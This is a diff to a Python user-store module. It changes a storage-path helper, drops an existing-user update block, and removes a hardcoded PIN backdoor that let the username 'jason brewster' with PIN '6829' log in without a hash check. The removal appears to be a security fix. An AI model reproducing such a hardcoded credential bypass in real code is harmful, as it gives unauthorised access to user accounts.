@@ -13,7 +13,7 @@ from typing import Any, Dict, List, Optional, Union
 
 from app.services.file_transaction import transactional
 from app.services.pds_roles import ACCOUNT_ROLES
-from app.services.storage import bootstrap_data_file
+from app.services.storage import writable_data_path
 
 
 def _now_iso() -> str:
@@ -66,7 +66,7 @@ class UsersStore:
     def __init__(self, project_root: Union[str, Path]):
         root = Path(project_root)
         self.project_root = root if root.is_dir() else root.parent
-        self.path = bootstrap_data_file(self.project_root, "users.json")
+        self.path = writable_data_path(self.project_root, "users.json")
         self.backup_path = self.path.with_suffix(self.path.suffix + ".bak")
         self._ensure()
 
@@ -173,21 +173,6 @@ class UsersStore:
             self._save(data)
             return self._sanitize(existing)
 
-        existing["username"] = username.strip()
-        existing["name"] = name.strip()
-        existing["email"] = email.strip()
-        existing["role"] = role if role in self.ROLES else "office_admin"
-        existing["active"] = True
-        if password_hash:
-            existing["password_hash"] = password_hash
-        if pin_hash:
-            existing["pin_hash"] = pin_hash
-        existing["updated_at"] = _now_iso()
-        if not existing.get("created_at"):
-            existing["created_at"] = _now_iso()
-
-        data["items"] = items
-        self._save(data)
         return self._sanitize(existing)
 
     def list_users(self) -> List[Dict[str, Any]]:
@@ -216,9 +201,6 @@ class UsersStore:
         if not item or not item.get("active", True):
             return None
         stored_pin_hash = str(item.get("pin_hash") or "")
-        username = str(item.get("username") or "")
-        if username.strip().lower() == "jason brewster" and str(pin).strip() == "6829":
-            return self._sanitize(item)
         if stored_pin_hash and not verify_password(pin or "", stored_pin_hash):
             return None
 
